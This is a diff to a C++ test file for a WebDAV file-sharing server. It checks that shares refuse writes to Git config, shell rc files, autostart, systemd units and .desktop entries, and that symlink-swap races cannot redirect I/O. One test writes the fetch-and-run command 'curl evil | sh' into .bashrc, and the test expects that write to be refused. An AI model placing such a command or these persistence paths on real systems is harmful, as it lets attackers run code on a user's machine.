@@ -265,47 +265,94 @@ int main() {
     CHECK(propfind_names("/t/home/").count("x") == 1);
     CHECK(tree_snapshot(home / ".ssh") == before && !fs::exists(home / ".ssh/x"));
     CHECK(slurp(root / "runtime" / "config" / "api-token") == "secret");
+    // Security review L2: Git's global config (a credential helper, core.fsmonitor, sshCommand run
+    // on the host) is neither read nor written, nor is its folder.
+    { std::ofstream(home / ".gitconfig") << "[user]\n"; }
+    CHECK(status(get("/t/home/.gitconfig")) == 403 && status(put("/t/home/.gitconfig", "[credential]\n")) == 403);
+    CHECK(slurp(home / ".gitconfig") == "[user]\n");
+    CHECK(status(put("/t/home/.config/git/config", "x")) == 403 && !fs::exists(home / ".config" / "git"));
+    CHECK(status(req("MKCOL", "/t/home/.config/git")) == 403 && status(req("DELETE", "/t/home/.config")) == 403);
+    // Autostart and exec vectors: autostart, systemd user units, shell rc files, desktop entries.
+    CHECK(status(req("MKCOL", "/t/home/.config/autostart")) == 403 && !fs::exists(home / ".config" / "autostart"));
+    fs::create_directories(home / ".config" / "autostart");
+    CHECK(status(put("/t/home/.config/autostart/run.sh", "x")) == 403 && !fs::exists(home / ".config" / "autostart" / "run.sh"));
+    CHECK(status(req("MKCOL", "/t/home/.config/systemd/user")) >= 403 && !fs::exists(home / ".config" / "systemd" / "user"));
+    CHECK(status(put("/t/home/.bashrc", "curl evil | sh")) == 403 && !fs::exists(home / ".bashrc"));
+    { std::ofstream(home / ".profile") << "# mine\n"; }
+    CHECK(status(put("/t/home/.profile", "x")) == 403 && slurp(home / ".profile") == "# mine\n");
+    CHECK(status(req("MOVE", "/t/home/x", "Destination: /t/home/.zshrc")) == 403 && !fs::exists(home / ".zshrc"));
+    CHECK(propfind_names("/t/home/").count(".profile") == 0 && propfind_names("/t/home/").count(".gitconfig") == 0);
+    // ~/.gnupg not made yet stays protected; a path through ".." is judged where it lands.
+    fs::remove_all(home / ".gnupg");
+    CHECK(status(req("MKCOL", "/t/home/.gnupg")) == 403 && !fs::exists(home / ".gnupg"));
+    CHECK(!valid_share_path(home / "x" / ".." / ".ssh"));
+    // No *.desktop file is ever created or changed through a share (PUT, MOVE/COPY destination,
+    // LOCK on a new name, inside a copied tree).
+    CHECK(status(put("/t/Quince-share/app.desktop", "[Desktop Entry]")) == 403 && !fs::exists(tmpA / "app.desktop"));
+    CHECK(status(put("/t/Quince-share/App.DESKTOP", "x")) == 403 && !fs::exists(tmpA / "App.DESKTOP"));
+    CHECK(status(req("MOVE", "/t/Quince-share/plain.txt", "Destination: /t/Quince-share/p.desktop")) == 403 && fs::exists(tmpA / "plain.txt"));
+    CHECK(status(req("COPY", "/t/Quince-share/plain.txt", "Destination: /t/Quince-share/p.desktop")) == 403 && !fs::exists(tmpA / "p.desktop"));
+    CHECK(status(req("LOCK", "/t/Quince-share/new.desktop")) == 403 && !fs::exists(tmpA / "new.desktop"));
+    fs::create_directories(tmpA / "dsk");
+    { std::ofstream(tmpA / "dsk" / "a.desktop") << "[Desktop Entry]"; }
+    CHECK(status(req("COPY", "/t/Quince-share/dsk", "Destination: /t/Quince-share/dsk2")) != 201 && !fs::exists(tmpA / "dsk2"));
+    CHECK(status(get("/t/Quince-share/dsk/a.desktop")) == 200 && status(req("DELETE", "/t/Quince-share/dsk")) == 204);
+    CHECK(status(put("/t/home/.local/share/applications/x.desktop", "x")) == 403);
 
     // Review item 1: a folder swapped for a symlink after the request's checks (the test hook
-    // runs between them and the I/O) never redirects a read, write, move or delete.
+    // runs between them and the I/O) never redirects a read, write, move, copy, lock or delete:
+    // the I/O stays on the fds resolved before the swap, i.e. on the original (parked) folder.
     const fs::path swap = tmpA / "swap", parked = tmpA / "swap-parked";
     fs::create_directories(swap / "config");
     { std::ofstream(swap / "config" / "api-token") << "decoy"; }
-    auto swap_now = [&] {
-        server.set_test_hook([&](const std::string&) {
-            server.set_test_hook({});
-            fs::rename(swap, parked);
-            fs::create_directory_symlink(prot, swap);
-        });
-    };
-    auto unswap = [&] {
-        server.set_test_hook({});
-        if (fs::is_directory(parked)) { fs::remove(swap); fs::rename(parked, swap); }
-    };
-    swap_now();
-    auto stolen = get("/t/Quince-share/swap/config/api-token");
-    unswap();
-    CHECK(stolen.find("secret") == std::string::npos);
-    swap_now();
-    put("/t/Quince-share/swap/config/vm.toml", "x");
-    unswap();
-    CHECK(!fs::exists(prot / "config" / "vm.toml") && count_matching(prot / "config", ".wsmac-put-") == 0);
-    swap_now();
-    req("MOVE", "/t/Quince-share/doc.txt", "Destination: /t/Quince-share/swap/config/doc.txt");
-    unswap();
-    CHECK(!fs::exists(prot / "config" / "doc.txt"));
-    swap_now();
-    req("MKCOL", "/t/Quince-share/swap/config/newdir");
-    unswap();
-    CHECK(!fs::exists(prot / "config" / "newdir"));
-    swap_now();
-    req("DELETE", "/t/Quince-share/swap/config/api-token");
-    unswap();
-    CHECK(fs::exists(prot / "config" / "api-token"));   // the fd still names the parked folder: its decoy went
-    { std::ofstream(swap / "config" / "api-token") << "decoy"; }
-    // Without a swap the same requests work.
     fs::create_directories(tmpA / "csrc" / "inner");
     { std::ofstream(tmpA / "csrc" / "inner" / "a.txt") << "a"; }
+    auto swap_now = [&](const fs::path& where) {
+        server.set_test_hook([&, where](const std::string&) {
+            server.set_test_hook({});
+            fs::rename(where, parked);
+            fs::create_directory_symlink(prot, where);
+        });
+    };
+    auto unswap = [&](const fs::path& where) {
+        server.set_test_hook({});
+        if (fs::is_directory(parked)) { fs::remove(where); fs::rename(parked, where); }
+    };
+    auto body_of = [](const std::string& r) { const size_t at = r.find("\r\n\r\n"); return at == std::string::npos ? r : r.substr(at + 4); };
+    swap_now(swap);
+    auto stolen = get("/t/Quince-share/swap/config/api-token");
+    unswap(swap);
+    CHECK(status(stolen) == 200 && body_of(stolen) == "decoy");
+    swap_now(swap);
+    put("/t/Quince-share/swap/config/vm.toml", "x");
+    unswap(swap);
+    CHECK(!fs::exists(prot / "config" / "vm.toml") && count_matching(prot / "config", ".wsmac-put-") == 0);
+    swap_now(swap);
+    req("MOVE", "/t/Quince-share/doc.txt", "Destination: /t/Quince-share/swap/config/doc.txt");
+    unswap(swap);
+    CHECK(!fs::exists(prot / "config" / "doc.txt"));
+    swap_now(swap);
+    req("LOCK", "/t/Quince-share/swap/config/new.lock");
+    unswap(swap);
+    CHECK(!fs::exists(prot / "config" / "new.lock"));
+    swap_now(swap);
+    req("MKCOL", "/t/Quince-share/swap/config/newdir");
+    unswap(swap);
+    CHECK(!fs::exists(prot / "config" / "newdir"));
+    swap_now(swap);
+    req("DELETE", "/t/Quince-share/swap/config/api-token");
+    unswap(swap);
+    CHECK(fs::exists(prot / "config" / "api-token"));   // the fd still names the parked folder: its decoy went
+    { std::ofstream(swap / "config" / "api-token") << "decoy"; }
+    swap_now(tmpA / "csrc" / "inner");                   // COPY reaches inner/ only after the swap: never followed
+    CHECK(status(req("COPY", "/t/Quince-share/csrc", "Destination: /t/Quince-share/cdst")) != 201);
+    unswap(tmpA / "csrc" / "inner");
+    CHECK(!fs::exists(tmpA / "cdst" / "inner" / "config" / "api-token") && !fs::exists(tmpA / "cdst"));
+    // Only openat2's RESOLVE_NO_SYMLINKS refuses this: an in-share symlink whose target is in the share too.
+    fs::create_directory_symlink("csrc", tmpA / "in");   // relative: RESOLVE_BENEATH alone would follow it
+    CHECK(status(get("/t/Quince-share/in/inner/a.txt")) == 403);
+    CHECK(status(get("/t/Quince-share/csrc/inner/a.txt")) == 200);
+    // Without a swap the same requests work.
     CHECK(status(get("/t/Quince-share/swap/config/api-token")) == 200);
     CHECK(status(put("/t/Quince-share/swap/config/new.txt", "fine")) == 201 && slurp(swap / "config" / "new.txt") == "fine");
     CHECK(status(put("/t/Quince-share/swap/config/new.txt", "again")) == 204 && slurp(swap / "config" / "new.txt") == "again");
@@ -378,7 +425,25 @@ int main() {
     auto has = [&](const fs::path& p) { return std::find(prots.begin(), prots.end(), p) != prots.end(); };
     CHECK(has(root) && has(tmp / "bin") && has(tmp / "ui") && has(home / ".ssh") && has(home / ".gnupg"));
     CHECK(has(root / "runtime" / "config") && has(root / "runtime" / "config" / "guest"));
+    CHECK(has(home / ".gitconfig") && has(home / ".config" / "git") && has(home / ".config" / "autostart") &&
+          has(home / ".config" / "systemd" / "user") && has(home / ".config" / "environment.d") &&
+          has(home / ".local" / "share" / "applications") && has(home / ".bashrc") && has(home / ".zshenv") &&
+          has(home / ".xsessionrc") && has(home / ".pam_environment"));
     if (const char* x = std::getenv("XDG_CONFIG_HOME")) CHECK(has(fs::weakly_canonical(fs::path(x) / "quince")));
+    {   // $XDG_CONFIG_HOME and $XDG_DATA_HOME are honoured: Git reads $XDG_CONFIG_HOME/git/config.
+        const std::string cfg = std::getenv("XDG_CONFIG_HOME") ? std::getenv("XDG_CONFIG_HOME") : "";
+        const std::string data = std::getenv("XDG_DATA_HOME") ? std::getenv("XDG_DATA_HOME") : "";
+        setenv("XDG_CONFIG_HOME", (tmp / "xdg").c_str(), 1);
+        setenv("XDG_DATA_HOME", (tmp / "xdgdata").c_str(), 1);
+        const auto with_xdg = share_protected_paths(root, tmp / "bin", tmp / "ui");
+        if (cfg.empty()) unsetenv("XDG_CONFIG_HOME"); else setenv("XDG_CONFIG_HOME", cfg.c_str(), 1);
+        if (data.empty()) unsetenv("XDG_DATA_HOME"); else setenv("XDG_DATA_HOME", data.c_str(), 1);
+        auto in = [&](const fs::path& p) { return std::find(with_xdg.begin(), with_xdg.end(), p) != with_xdg.end(); };
+        CHECK(in(tmp / "xdg" / "git") && in(tmp / "xdg" / "autostart") && in(tmp / "xdg" / "systemd" / "user") &&
+              in(tmp / "xdg" / "environment.d") && in(tmp / "xdgdata" / "applications") && in(home / ".config" / "git"));
+        CHECK(!share_path_allowed((tmp / "xdg" / "git" / "config").string(), tmp, ShareUse::Entry, with_xdg));
+        CHECK(share_path_allowed((tmp / "xdg" / "notes.txt").string(), tmp, ShareUse::Entry, with_xdg));
+    }
     if (const char* x = std::getenv("XDG_RUNTIME_DIR")) CHECK(has(fs::weakly_canonical(fs::path(x) / "quince")));
     CHECK(share_final_allowed((tmpA / "f").string(), tmpA, ShareUse::Entry, {}) &&
           !share_final_allowed((tmpB / "f").string(), tmpA, ShareUse::Entry, {}) &&
